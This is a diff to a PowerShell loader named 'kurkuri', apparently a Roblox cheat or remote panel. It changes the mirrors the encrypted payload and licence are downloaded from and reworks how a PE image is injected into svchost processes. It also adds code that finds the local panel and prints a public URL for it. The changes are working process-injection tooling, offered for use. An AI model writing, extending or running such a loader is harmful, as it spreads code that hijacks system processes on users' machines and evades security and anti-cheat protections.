@@ -1,10 +1,10 @@
 $TestMap = $false
 $NoElev = $false
 $LocalPayload = ''
-$PayloadUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/payload.enc'
-$LicUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/lic.json'
+$PayloadUrl = 'https://v8kg.github.io/kurkuri-panel/payload.enc'
+$LicUrl = 'https://v8kg.github.io/kurkuri-panel/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261229-041854'
+$LoaderRev = 'kurkuri-rev-20261229-051059'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -95,6 +95,9 @@ function Get-MirrorList([string]$url) {
         $out.Add("https://github.com/$u/$r/raw/$b/$p")
         $out.Add("https://cdn.jsdelivr.net/gh/$u/$r@$b/$p")
         $out.Add("https://cdn.statically.io/gh/$u/$r/$b/$p")
+        if ($u -eq 'b9xr' -and $r -eq 'kurkuri') {
+            $out.Add("https://v8kg.github.io/kurkuri-panel/$p")
+        }
     }
     return $out
 }
@@ -1132,7 +1135,7 @@ function Clear-LauncherConsole {
 
 function New-HostConfig([byte[]]$payload) {
     $cap = [long](65536 + $payload.Length)
-    $name = 'Local\KurkuriHostCfg'
+    $name = 'Local\KurkuriHostCfg2'
     $map = $null
     try {
         $map = [IO.MemoryMappedFiles.MemoryMappedFile]::CreateNew($name, $cap)
@@ -1207,6 +1210,48 @@ function Get-SvchostTargets {
     return $list
 }
 
+function Get-LivePanelInfo {
+    param([int]$WaitMs = 25000, [int]$PublicWaitMs = 35000)
+    $info = [pscustomobject]@{ Port = 0; Local = ''; Public = '' }
+    $sw = [Diagnostics.Stopwatch]::StartNew()
+    $state = $null
+    while ($sw.ElapsedMilliseconds -lt $WaitMs) {
+        foreach ($p in 8787..8836) {
+            try {
+                $resp = Invoke-WebRequest -Uri ("http://127.0.0.1:{0}/api/state" -f $p) -UseBasicParsing -TimeoutSec 1
+                if ($resp.StatusCode -eq 200) {
+                    $j = $resp.Content | ConvertFrom-Json
+                    if ($j -and [int]$j.port -gt 0) {
+                        $state = $j
+                        $info.Port = [int]$j.port
+                        $info.Local = [string]$j.url
+                        $info.Public = [string]$j.publicUrl
+                        break
+                    }
+                }
+            } catch { }
+        }
+        if ($state) { break }
+        Start-Sleep -Milliseconds 200
+    }
+    if (-not $info.Local -and $info.Port -gt 0) { $info.Local = "http://127.0.0.1:$($info.Port)/" }
+    $deadline = $WaitMs + $PublicWaitMs
+    while ($info.Port -gt 0 -and -not $info.Public -and $sw.ElapsedMilliseconds -lt $deadline) {
+        Start-Sleep -Milliseconds 400
+        try {
+            $resp = Invoke-WebRequest -Uri ("http://127.0.0.1:{0}/api/state" -f $info.Port) -UseBasicParsing -TimeoutSec 1
+            if ($resp.StatusCode -eq 200) {
+                $j = $resp.Content | ConvertFrom-Json
+                if ($j) {
+                    if ($j.url) { $info.Local = [string]$j.url }
+                    if ($j.publicUrl) { $info.Public = [string]$j.publicUrl; break }
+                }
+            }
+        } catch { }
+    }
+    return $info
+}
+
 function Stop-ExistingHost {
     $targets = @(Get-SvchostTargets)
     $had = $false
@@ -1237,19 +1282,21 @@ function Stop-ExistingHost {
 function Start-DeskInject([byte[]]$pe) {
     $targets = @(Get-SvchostTargets)
     if ($targets.Count -eq 0) { return $false }
+    $fresh = @()
+    $stale = @()
     foreach ($tpid in $targets) {
-        try {
-            if ([Kurkuri.Native]::Live([uint32]$tpid)) { return $true }
-        } catch { }
+        $isLive = $false
+        try { $isLive = [Kurkuri.Native]::Live([uint32]$tpid) } catch { $isLive = $false }
+        if ($isLive) { $stale += $tpid } else { $fresh += $tpid }
     }
-    foreach ($tpid in $targets) {
+    foreach ($tpid in @($fresh + $stale)) {
         $ok = $false
         try { $ok = [Kurkuri.Core]::Inject([uint32]$tpid, $pe) } catch { $ok = $false }
         if (-not $ok) { continue }
         try {
             if ([Kurkuri.Native]::WaitLive([uint32]$tpid, 15000)) { return $true }
         } catch { }
-        return $false
+        continue
     }
     return $false
 }
@@ -1406,8 +1453,19 @@ function Main-Launcher {
         Fail 'injection failed'
         return
     }
-    Write-Ok 'armed - open roblox whenever, f8 = overlay'
+    $links = $null
+    try { $links = Get-LivePanelInfo } catch { $links = $null }
     Clear-LauncherConsole
+    Write-Host ((Paint '  [+] ' '7FA9EE') + (Paint 'armed' 'C2CEE6'))
+    if ($links -and $links.Local) {
+        Write-Host ((Paint '  panel  ' '628FDB') + (Paint $links.Local 'C2CEE6'))
+    }
+    if ($links -and $links.Public) {
+        Write-Host ((Paint '  public ' '628FDB') + (Paint $links.Public 'F06890'))
+    } elseif ($links -and $links.Port -gt 0) {
+        Write-Host ((Paint '  public ' '628FDB') + (Paint 'starting, check the panel header in a few seconds' '7186B3'))
+    }
+    Write-Host ((Paint '  overlay ' '628FDB') + (Paint 'F8' 'C2CEE6') + (Paint '   open roblox whenever' '7186B3'))
 }
 
 Main-Launcher
